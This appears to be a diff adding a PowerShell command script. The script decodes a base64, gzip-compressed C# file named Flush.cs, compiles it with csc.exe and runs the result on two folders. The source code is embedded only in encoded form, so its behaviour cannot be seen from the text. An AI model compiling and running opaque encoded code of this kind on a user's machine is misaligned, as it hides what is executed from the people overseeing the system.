@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 900
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\Flush.cs') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICCsLN2sCA0ZsdXNoLmNzALVVbW/aSBD+nl8xx6f14fMZWlVtiO/US1I1p0CqulJ1R1G12GNY2ewi7zoQEP/9ZtcGEkh6kS73ASUznp3nmfdKCzmB+E4bnPWguicFF4JPpNJGJPrgy9XNgeJzJY2YYXAlDZZqHmN5KxI8fPZlWiJPSbHV90VSKq0yE3wV8lU3iHmGH7lMC3p6og0naEgKrjV8gvUJwPCiKK5mc1Ua1pImLYqAfi1vBI0tLglegpAGBuZDUenpH1WWYak/iAIvl8z6t//WGDD1obK2WcEn2gci/8mUMG+00ofxncHhCITyegfoOeFgQZQtAR9iNNdcm8uyVGVkygqPOI2VKsBRsgQaWkeEHE7z8FaJFCixTJvSJmsx5cZ3sRmXR10LyBOK431ihJJnpPDp9xsoiZ5LGUCddQrDQAQSF1tF42XUg9io+YKbZAoLMtlJQWx4aQa4YI4WQKZKYBZTRGFPnDUOeqLdJixHZoaR6IEZilG0R2IpFjjhBpm3tj6ci5xc5GeWfC+374kwm6Gfez3YeLWLGp9ZzRbe2gOr3cKSIMF4sAz+VEJuSZ4rqVWBwddSGLwW5La1Dv1fXr/eAEWVC1h3Nqew7p6GQRhuYKZBctArU+Xow/rVAzU9wJzKW6d+l/ZFcFnwucY0+KIML/qiKITGRMlU/8oaq58tVe/Hts7Est4cVL3PxbbsVDe+rWTTCGnEhyGV7UKUmBhV3gXnBGlwJ7OUctb07tgVwgnvQnr1MJOuz20ayWg4Wnf8t5stGOy6K5JR1Pm9G4anb8Je8832ZasyC1WuUArK3IrPhbZ/ZjnJiUBgY1zRaFHHe5RCmqa6U3fN4PrFd71AfeEWArOzEBsiN4PMEd8rWNpuffvGW+1Zu/W91c59+6mvUmyi9zzI6qKzsR/64+Aa5cRM6376F9ZuLpmb25ejOv4R1fVTZLPgHpne5mny4J7TKKhqMm0ieTnyyZPknfw+oe2u6wicIp7yEoMBTbHfcYqbuV1IjUnD8jlx23o9o2LNeofBzff4r8E5675g4dL/VLj96Am1n73OGxpYy0NHj16mLHh4CvyuX5+j4G86qIRkbxCIjOmfotCzq0gt3DK/XCboUs00bZjYbQjWWra8xxKpKebDGwR2TFczweX/2/o3c5T3e+czbcnD/tnpKNFHt/IwRceT7aLgtLhXi7tnBGNdBX11i0erxcmrnfzIDtFVveWeC3NB30wD9Kjj+sTtV/r2gV8vAnckNif/AMbNXPiuCQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\Flush.cs'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\Flush.cs').Length
+XX
+ps <<XX
+cd C:\rs
+& C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /nologo /platform:x64 /out:Flush.exe Flush.cs
+.\Flush.exe C:\rs\ff
+'--- D:'
+.\Flush.exe D:\ff
+XX
